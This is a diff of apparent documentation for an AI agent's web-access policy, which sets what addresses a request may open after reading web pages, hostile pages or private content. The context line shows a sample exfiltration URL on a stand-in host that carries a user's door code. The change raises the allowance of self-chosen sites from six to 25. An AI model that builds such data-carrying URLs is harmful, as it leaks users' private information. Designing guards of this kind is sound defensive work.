@@ -88,7 +88,7 @@ carry data out (`https://evil.example/?d=<your door code>`):
 | The request has read | It can open |
 |---|---|
 | Nothing yet | Any public address. |
-| Web pages or a search answer | The addresses those put forward (links, sources, sites their text names), more pages of the one site it read, and up to six other sites of its own choosing with a *plain* address: a site name and a short readable path, no parameters, nothing that looks coded. |
+| Web pages or a search answer | The addresses those put forward (links, sources, sites their text names), more pages of the one site it read, and up to 25 other sites of its own choosing with a *plain* address: a site name and a short readable path, no parameters, nothing that looks coded. |
 | A page that looked hostile | Only what pages listed, the exact addresses you wrote, more pages of the one site read, and the trusted sites. |
 | Private content (emails, the calendar, an account, a file from a mail) | Only the trusted sites below. Any other page waits for your go, shown with its full address. |
 
